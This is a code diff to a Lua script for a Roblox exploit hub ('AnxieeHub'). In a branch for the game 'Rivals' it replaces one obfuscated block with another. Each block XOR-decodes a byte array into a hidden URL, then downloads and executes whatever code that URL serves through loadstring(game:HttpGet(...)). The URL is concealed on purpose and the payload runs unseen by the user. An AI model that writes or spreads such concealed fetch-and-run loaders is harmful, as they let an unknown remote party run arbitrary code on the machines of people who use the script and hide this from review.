@@ -283,13 +283,13 @@ execBtn.MouseButton1Click:Connect(function()
     end)
 
     if gm.Name == "Rivals" then
-        local _qrkn=game:GetService("RunService")
-        local _mhy9={{207,211,211,215,212},{157,136,136,212,204},{221,192,206,211,198},{214,192,193,208,195},{221,221,192,215,207},{194,223,208,137,212},{210,215,198,197,198},{212,194,137,196,200},{136,193,210,201,196},{211,206,200,201,212},{136,209,150,136,203},{200,198,195,138,212},{196,213,206,215,211},{136,196,146,194,149},{150,195,147,151,159},{150,147,195}}
-        local _6tcz="" for _,_8vq5 in ipairs(_mhy9) do for _,_qr38 in ipairs(_8vq5) do _6tcz=_6tcz..string.char(_qr38) end end
-        local _pf5o=167 local _gf4j="" for _i6n5=1,#_6tcz do _gf4j=_gf4j..string.char(bit32.bxor(string.byte(_6tcz,_i6n5),_pf5o)) end _6tcz=_gf4j
-        if _qrkn then
-            loadstring(game:HttpGet(_6tcz))()
-        end
+        local _eod1=game:GetService("RunService")
+local _gcy5={{166,186,186,190,189},{244,225,225,189,165},{180,169,167,186,175},{191,169,168,185,170},{180,180,169,190,166},{171,182,185,224,189},{187,190,175,172,175},{189,171,224,173,161},{225,168,187,160,173},{186,167,161,160,189},{225,184,255,225,162},{161,175,170,227,189},{173,188,167,190,186},{225,251,247,251,175},{247,175,170,168,171},{248,168,252}}
+local _s8td="" for _,_qkh4 in ipairs(_gcy5) do for _,_kvyp in ipairs(_qkh4) do _s8td=_s8td..string.char(_kvyp) end end
+local _x22v=206 local _aiv2="" for _gjjh=1,#_s8td do _aiv2=_aiv2..string.char(bit32.bxor(string.byte(_s8td,_gjjh),_x22v)) end _s8td=_aiv2
+if _eod1 then
+loadstring(game:HttpGet(_s8td))()
+end
     end
 
     print(("[AnxieeHub] Execute: %s"):format(gm.Name))
